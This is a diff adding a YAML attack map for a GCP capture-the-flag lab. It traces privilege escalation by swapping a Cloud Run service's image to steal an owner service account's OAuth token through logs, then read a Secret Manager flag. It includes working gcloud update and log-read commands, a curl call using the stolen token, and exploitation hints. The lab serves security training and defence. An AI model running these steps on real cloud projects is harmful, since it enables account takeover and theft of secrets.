@@ -1,0 +1,114 @@
+attackMap:
+  nodes:
+    - id: starting-principal
+      label: "Starting Service Account"
+      type: principal
+      subType: service-account
+      arn: "//iam.googleapis.com/projects/{project_id}/serviceAccounts/pl-prod-cri002-start@{project_id}.iam.gserviceaccount.com"
+      access:
+        type: assumed-breach-credentials
+      description: >
+        You have gained access to this principal's GCP credentials (phished developer
+        workstation, compromised CI/CD pipeline, leaked service account key, or a
+        deployment grant for an unrelated automation task). You are now operating as
+        this service account. It holds no project-level roles of its own. However, it
+        has been granted a minimal custom role delivering `iam.serviceAccounts.actAs`,
+        bound directly on one other service account in the project (and nowhere else),
+        plus a second custom role delivering `run.services.update` and
+        `run.operations.get` at the project level (a separate helpful role adds the
+        demo-payload mechanics `run.services.get` and `logging.logEntries.list`) --
+        never a bundling predefined role like `roles/run.admin`.
+
+    - id: victim-cloud-run-service
+      label: "Victim Cloud Run Service"
+      type: resource
+      subType: cloud-run-service
+      arn: "//run.googleapis.com/projects/{project_id}/locations/{region}/services/pl-cri002-victim-{resource_suffix}"
+      description: >
+        A pre-existing Cloud Run service that already runs as the privileged target
+        service account. The attacker does not create anything -- they UPDATE this
+        service in place, swapping its container image for the PUBLIC Docker Hub image
+        `docker.io/library/python:3.13-slim` with a command override. No Artifact
+        Registry access is involved; Cloud Run's service agent pulls the public image
+        server-side. The new revision runs with the target service account's identity
+        attached, and the attacker's payload reads that identity's OAuth token from the
+        instance metadata server and prints it to Cloud Run logs.
+
+    - id: target-sa
+      label: "Privileged Service Account"
+      type: principal
+      subType: service-account
+      isAdmin: true
+      arn: "//iam.googleapis.com/projects/{project_id}/serviceAccounts/pl-prod-cri002-target@{project_id}.iam.gserviceaccount.com"
+      description: >
+        This service account holds `roles/owner` on the project -- full administrative
+        control, including IAM policy management and secret access
+        (`secretmanager.versions.access`). The victim Cloud Run service runs as this
+        identity; anyone who can replace the service's image inherits it.
+
+    - id: ctf-flag
+      label: "CTF Flag"
+      type: resource
+      subType: secret-manager-secret
+      isTarget: true
+      arn: "//secretmanager.googleapis.com/projects/{project_id}/secrets/pl-gcp-cloudrunserviceimages-002-flag/versions/latest"
+      description: >
+        The CTF flag, stored as the latest version of a Secret Manager secret.
+        Retrieving it requires `secretmanager.versions.access`, which `roles/owner`
+        includes. Read it using the OAuth token exfiltrated from the hijacked service's
+        logs.
+
+  edges:
+    - from: starting-principal
+      to: victim-cloud-run-service
+      label: "run.services.update + iam.serviceAccounts.actAs"
+      description: >
+        The starting service account holds `iam.serviceAccounts.actAs` on the
+        privileged target service account plus `run.services.update` at the project
+        level -- both through minimal custom roles. Cloud Run re-checks
+        `iam.serviceAccounts.actAs` on the service's CURRENT runtime service account
+        for ANY update, including this image-only change that does not touch the SA
+        field, so the actAs grant is mandatory. `run.services.update` authorizes
+        replacing the victim's container image with a public Docker Hub image plus a
+        command override. The swapped-in payload fetches the target's OAuth token and
+        email from the local metadata server and prints them (flushed) to Cloud Run
+        logs; the starting account polls the update LRO (`run.operations.get`), fetches
+        the service URL (`run.services.get`), optionally invokes the service, and reads
+        the exfiltrated token back from the logs (`logging.logEntries.list`).
+      hints:
+        - "You cannot create a new service here, but you can UPDATE an existing one. Enumerate Cloud Run services (run.services.list), find one running as a privileged service account, and swap its image. Cloud Run enforces iam.serviceAccounts.actAs on the service's CURRENT runtime SA for any update -- even an image-only change -- so you need actAs on that SA."
+        - "A public Docker Hub image (docker.io/library/python:3.13-slim) with a command override needs no registry permissions -- Cloud Run's service agent pulls it server-side. The update creates a new revision whose container starts for the health check; your startup payload exfiltrates before you ever invoke it."
+        - "Container stdout is block-buffered -- flush your print calls or the token never reaches Cloud Logging. Read it back from the Cloud Run revision logs. See https://pathfinding.cloud/paths/gcp-cloudrunserviceimages-002 for details."
+      commands:
+        - description: "Update the existing victim service, swapping its image for a public Docker Hub image running the exfil payload"
+          command: "gcloud run services update pl-cri002-victim-{resource_suffix} --image=docker.io/library/python:3.13-slim --region={region} --project={project_id} --command=python --args=-c --args='import os;exec(os.environ[\"EXFIL_PAYLOAD\"])' --env-vars-file=<payload.yaml> --impersonate-service-account=pl-prod-cri002-start@{project_id}.iam.gserviceaccount.com"
+        - description: "Read the exfiltrated OAuth token from the Cloud Run logs (logging.logEntries.list -- the exfil channel)"
+          command: "gcloud logging read 'resource.type=cloud_run_revision AND resource.labels.service_name=pl-cri002-victim-{resource_suffix} AND resource.labels.location={region}' --project={project_id} --impersonate-service-account=pl-prod-cri002-start@{project_id}.iam.gserviceaccount.com --limit=20 --format='value(textPayload)'"
+
+    - from: victim-cloud-run-service
+      to: target-sa
+      label: "Exfiltrate OAuth token"
+      description: >
+        The swapped-in container's payload queries its local metadata server
+        (`http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/`
+        with a `Metadata-Flavor: Google` header) and prints the OAuth access token and
+        email of the identity the new revision runs as -- the target service account --
+        to stdout, which lands in Cloud Logging. The attacker reads that token back with
+        `logging.logEntries.list` and holds a raw bearer token authorized as the target
+        service account, inheriting its project `roles/owner` permissions.
+      hints: []
+      commands: []
+
+    - from: target-sa
+      to: ctf-flag
+      label: "Read CTF flag"
+      description: >
+        Using the exfiltrated OAuth access token for the target service account, read
+        the flag from Secret Manager. The target service account holds `roles/owner`,
+        which natively includes `secretmanager.versions.access`.
+      hints:
+        - "The token you exfiltrated is a raw bearer token, not a gcloud impersonation session -- use it directly as an Authorization header against the REST API."
+        - "roles/owner includes secretmanager.versions.access -- the bearer token alone authorizes the Secret Manager REST API's :access suffix on the version resource name."
+      commands:
+        - description: "Retrieve the CTF flag using the exfiltrated access token"
+          command: "curl -H \"Authorization: Bearer $EXFILTRATED_TOKEN\" \"https://secretmanager.googleapis.com/v1/projects/{project_id}/secrets/pl-gcp-cloudrunserviceimages-002-flag/versions/latest:access\""
